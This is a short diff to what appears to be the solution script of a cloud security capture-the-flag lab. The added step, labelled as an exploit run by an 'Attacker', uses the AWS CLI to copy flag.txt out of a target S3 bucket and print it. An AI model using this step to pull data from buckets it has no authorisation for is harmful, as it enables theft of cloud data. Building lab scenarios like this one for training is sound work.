@@ -389,6 +389,19 @@ else
 fi
 echo ""
 
+# [EXPLOIT] Capture the CTF flag from the target bucket
+echo -e "${YELLOW}Capturing CTF flag from S3 bucket${NC}"
+show_attack_cmd "Attacker" "aws s3 cp s3://$TARGET_BUCKET/flag.txt - --region $AWS_REGION"
+FLAG_VALUE=$(aws s3 cp s3://$TARGET_BUCKET/flag.txt - --region $AWS_REGION 2>/dev/null)
+if [ -n "$FLAG_VALUE" ] && [ "$FLAG_VALUE" != "None" ]; then
+    echo -e "${GREEN}✓ Flag captured: ${FLAG_VALUE}${NC}"
+    echo -e "${GREEN}✅ CTF FLAG CAPTURED!${NC}"
+else
+    echo -e "${RED}✗ Failed to read flag from s3://$TARGET_BUCKET/flag.txt${NC}"
+    exit 1
+fi
+echo ""
+
 # Restore helpful permissions for manual exploration
 restore_helpful_permissions "$SCRIPT_DIR/scenario.yaml"
 
